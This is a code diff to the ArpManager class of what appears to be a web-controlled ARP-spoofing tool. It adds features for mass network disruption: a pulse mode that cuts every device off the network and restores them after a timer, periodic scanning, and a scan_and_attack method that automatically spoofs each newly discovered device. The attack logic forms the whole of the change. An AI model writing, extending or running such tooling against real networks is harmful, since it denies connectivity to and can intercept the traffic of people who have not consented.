@@ -130,6 +130,10 @@ class ArpManager:
         self.is_running = True
         self.global_state = False # True = Everyone Cut
         self.bw_lock = threading.Lock()
+        self.periodic_interval = None   # None = disabled, number = seconds between scans
+        self.periodic_thread = None     # Background scan thread reference
+        self.pulse_duration = None      # Pulse mode duration in seconds (None = disabled)
+        self.pulse_timer = None         # Timer object for pulse auto-stop
         self._init_system()
         
         # Start Sniffing Thread (Bandwidth)
@@ -347,6 +351,56 @@ class ArpManager:
             self._restore(ip, info["mac"])
         self._toggle_ip_forwarding(enable=True)
 
+    def start_periodic_scan(self, interval):
+        """Start periodic network scanning at given interval (seconds)"""
+        if self.periodic_thread is not None:
+            return False, "Periodic scan already running"
+        self.periodic_interval = interval
+        self.periodic_thread = threading.Thread(target=self._periodic_scan_loop, args=(interval,), daemon=True)
+        self.periodic_thread.start()
+        return True, f"Periodic scan started: every {interval} seconds"
+
+    def stop_periodic_scan(self):
+        """Stop periodic scan and restore all targets"""
+        self.periodic_interval = None
+        if self.periodic_thread is not None:
+            self.periodic_thread = None
+        self.toggle_all(False, None)
+        return True, "Periodic scan stopped, all targets restored"
+
+    def set_pulse_duration(self, seconds):
+        """Set pulse mode duration in seconds"""
+        self.pulse_duration = seconds
+        self.pulse_timer = None
+        return True, f"Pulse mode set: {seconds} seconds"
+
+    def pulse_attack(self):
+        """Start pulse mode - cut all devices, auto-restore after duration"""
+        if self.pulse_duration is None:
+            return False, "Pulse duration not set. Use set_pulse_duration() first"
+        self.toggle_all(True, None)
+        import threading
+        import time as t
+        def restore_after_pulse():
+            t.sleep(self.pulse_duration)
+            self.toggle_all(False, None)
+            self.pulse_duration = None
+            self.pulse_timer = None
+        self.pulse_timer = threading.Thread(target=restore_after_pulse, daemon=True)
+        self.pulse_timer.start()
+        return True, f"Pulse mode active: will restore in {self.pulse_duration} seconds"
+
+    def scan_and_attack(self):
+        """Scan network and auto-attack any new devices not already being tracked"""
+        devices = self.scan()
+        newly_attacked = []
+        for dev in devices:
+            ip = dev["ip"]
+            mac = dev["mac"]
+            if ip not in self.active_targets:
+                self.toggle_attack(ip, mac, True)
+                newly_attacked.append(dev)
+        return True, f"Scanned {len(devices)} devices, attacked {len(newly_attacked)} new ones"
 manager = ArpManager()
 
 @app.route('/')
